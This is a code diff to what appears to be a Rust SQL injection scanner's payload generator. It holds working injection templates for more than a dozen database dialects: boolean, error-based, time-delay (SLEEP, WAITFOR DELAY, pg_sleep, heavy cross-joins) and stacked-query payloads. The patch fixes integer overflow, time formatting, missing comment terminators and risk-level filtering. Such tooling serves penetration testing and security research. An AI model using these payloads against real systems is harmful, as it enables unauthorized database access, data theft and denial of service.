@@ -142,7 +142,7 @@ fn delay_expr(dbms: &str, n: u32) -> Vec<String> {
     match dbms {
         "mysql" | "mariadb" => vec![
             format!("SLEEP({})", n),
-            format!("BENCHMARK({},MD5('x'))", n * 500_000),
+            format!("BENCHMARK({},MD5('x'))", n.saturating_mul(500_000)),
             format!("(SELECT {} FROM (SELECT SLEEP({}))t)", 1, n),
             format!("IF(1=1,SLEEP({}),0)", n),
         ],
@@ -151,7 +151,7 @@ fn delay_expr(dbms: &str, n: u32) -> Vec<String> {
             format!("1=(SELECT 1 FROM pg_sleep({}))", n),
         ],
         "mssql" => vec![
-            format!("WAITFOR DELAY '0:0:{}'", n),
+            format!("WAITFOR DELAY '{}:{:02}:{:02}'", n / 3600, (n / 60) % 60, n % 60),
             format!("(SELECT 1 WHERE 1=1 AND {}>0)", n),
         ],
         "oracle" => vec![
@@ -159,7 +159,7 @@ fn delay_expr(dbms: &str, n: u32) -> Vec<String> {
             "1=(CASE WHEN 1=1 THEN 1 ELSE 1/0 END)".to_string(),
         ],
         "sqlite" => vec![
-            format!("randomblob({})", n * 100_000_000),
+            format!("randomblob({})", n.saturating_mul(100_000_000)),
             format!("1=(SELECT 1 FROM sqlite_master WHERE 1=1 AND {}>0)", n),
         ],
         // ---- extended dialects -------------------------------------------------
@@ -171,7 +171,7 @@ fn delay_expr(dbms: &str, n: u32) -> Vec<String> {
             // Firebird: recursive CTE spin, or a heavy count
             "1=(SELECT count(*) FROM rdb$fields a, rdb$fields b)".into(),
         ],
-        "sybase" => vec![format!("WAITFOR DELAY '0:0:{}'", n)],
+        "sybase" => vec![format!("WAITFOR DELAY '{}:{:02}:{:02}'", n / 3600, (n / 60) % 60, n % 60)],
         "informix" => vec!["1=(SELECT count(*) FROM systables a, systables b, systables c)".into()],
         "h2" => vec![format!("1=(SELECT SLEEP({}))", n), format!("CALL SLEEP({})", n)],
         "hsqldb" => vec![format!("1=(SELECT SLEEP({}))", n), "CALL 1".into()],
@@ -406,7 +406,8 @@ pub fn metadata_query(kind: &str, dbms: &str, scope: &str, table: &str) -> Strin
 
 /// Build the full payload set for one DBMS at a given risk level.
 pub fn generate(dbms: &str, risk: u8, delay_secs: u32) -> Vec<Payload> {
-    let d = dbms.to_ascii_lowercase();
+    let delay_secs = delay_secs.min(3600);
+    let d = normalize_dialect(dbms);
     let cm = comment_for(&d).to_string();
     let mut out = Vec::new();
 
@@ -417,8 +418,8 @@ pub fn generate(dbms: &str, risk: u8, delay_secs: u32) -> Vec<Payload> {
         out.push(Payload {
             family: Family::Boolean,
             dbms: d.clone(),
-            sql: format!("{{v}}'{}{}1{}1{}", op, cmp, op, cm),
-            template: format!("{{v}}'{}{}1{}1{}", op, cmp, op, cm),
+            sql: format!("{{v}}'{}1{}1{}", op, cmp, cm),
+            template: format!("{{v}}'{}1{}1{}", op, cmp, cm),
             risk,
             needs_columns: false,
             comment: cm.clone(),
@@ -430,7 +431,7 @@ pub fn generate(dbms: &str, risk: u8, delay_secs: u32) -> Vec<Payload> {
         out.push(Payload {
             family: Family::Error,
             dbms: d.clone(),
-            sql: format!("{{v}}' AND {}", e),
+            sql: format!("{{v}}' AND {}{}", e, cm),
             template: format!("{{v}}' AND {}{}", e, cm),
             risk: 2,
             needs_columns: false,
@@ -475,7 +476,7 @@ pub fn generate(dbms: &str, risk: u8, delay_secs: u32) -> Vec<Payload> {
         out.push(Payload {
             family: Family::Time,
             dbms: d.clone(),
-            sql: format!("{{v}}' AND {}", expr),
+            sql: format!("{{v}}' AND {}{}", expr, cm),
             template: format!("{{v}}' AND {}{}", expr, cm),
             risk: 1,
             needs_columns: false,
@@ -495,7 +496,7 @@ pub fn generate(dbms: &str, risk: u8, delay_secs: u32) -> Vec<Payload> {
             out.push(Payload {
                 family: Family::Stacked,
                 dbms: d.clone(),
-                sql: format!("{{v}}'; {}", s),
+                sql: format!("{{v}}'; {}{}", s, cm),
                 template: format!("{{v}}'; {}{}", s, cm),
                 risk: 3,
                 needs_columns: false,
@@ -527,6 +528,9 @@ pub fn generate(dbms: &str, risk: u8, delay_secs: u32) -> Vec<Payload> {
             comment: cm.clone(),
         });
     }
+    // Risk gating is a contract: a risk-1 run must not receive risk-2/3
+    // payloads just because generate() built them.
+    out.retain(|p| p.risk <= risk.max(1));
     out
 }
 
